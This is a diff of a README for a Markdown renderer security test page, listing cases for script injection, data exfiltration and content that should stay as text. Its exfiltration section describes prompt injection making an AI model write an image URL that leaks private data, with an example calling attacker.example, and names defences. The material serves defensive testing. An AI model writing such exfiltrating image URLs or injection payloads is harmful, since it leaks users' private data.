@@ -1,45 +1,65 @@
-# Markdown Examples
+# Markdown Test Cases
 
-This repository contains an HTML file showcasing various Markdown syntax examples and corresponding code snippets. The provided HTML file allows you to explore and understand how different Markdown elements are formatted.
+Markdown cases to paste into any app that renders Markdown (chat, comments, notes, AI chat interfaces), each with the result a correct and safe renderer should give.
 
-## Table of Contents
+**Page:** https://stavares843.github.io/markdown-testing/markdown-testing.html
 
+## What's covered
+
+**Syntax**
 - Headers
 - Emphasis
-- Lists
+- Unordered list
+- Ordered list
 - Links
 - Images
 - Blockquotes
-- Code
-- Extended Markdown Test
+- Inline code
+- Fenced code block
+- Table of contents with anchors
 - Abbreviations
-- Escaping Characters
-- Superscript in Links
-- Strikethrough in Tables
-- Script Execution
-- Cross-Site Scripting (XSS)
-- External Resource Inclusion
-- File Inclusion
-- Malformed Links with JavaScript
-- CSRF Token Manipulation
-- Remote Code Execution (RCE) through Shell Commands
-- Cross-Origin Resource Sharing (CORS) Bypass
-- JavaScript Execution in Inline Code
-- Local File Inclusion
-- Using Special Characters for Code Injection
-- Remote Resource Inclusion
-- Data URL Payloads
-- Using javascript: in HREF
-- URL Redirection
-- CSRF Attack
-- Using JavaScript URIs
-- Inline Math Blocks
+- Escaping characters
+- Raw HTML: superscript
+- Strikethrough in tables
+- Task list
 
-## How to Use
+**Script injection**
+- javascript: link
+- javascript: link, obfuscated
+- javascript: in a reference link
+- javascript: autolink
+- javascript: in an image
+- data: HTML URL
+- Attribute breakout in an image URL
+- Raw HTML: script and event handlers
+- Raw HTML: links and frames
+- file: URLs
+- KaTeX \href
 
-1. Go to this [page](https://stavares843.github.io/markdown-testing/markdown-testing.html)
-2. Explore the Markdown examples and corresponding code snippets.
-3. Click the "Copy Code" buttons to copy the code to your clipboard.
+**Data exfiltration**
+- Image with data in the URL
+- Reference-style image with data
+- Raw HTML image with data
+- Image from an unknown domain
+- Link text that hides the real URL
+
+**Should stay as text**
+- Shell command in a code block
+- Python in a code block
+- javascript: inside inline code
+- Script text inside math
+
+## Data exfiltration
+
+When an app renders Markdown written by an AI model, prompt injection can make the model write an image whose URL carries private data, such as `![](https://attacker.example/p.png?d=SECRET)`. The browser loads the image and sends the data, with no click and no script. HTML sanitizers like DOMPurify allow these images by default because they aren't XSS. Blocking them needs an image domain allowlist, an image proxy, or a Content-Security-Policy `img-src` rule.
+
+## How to use
+
+1. Open the page.
+2. Copy a case (or use Copy all) and paste it into your app.
+3. Compare what renders with the Expected line under the case.
+
+Every payload is shown as plain text on the page and runs nothing. Exfiltration cases use `attacker.example`, a reserved domain.
 
 ## License
 
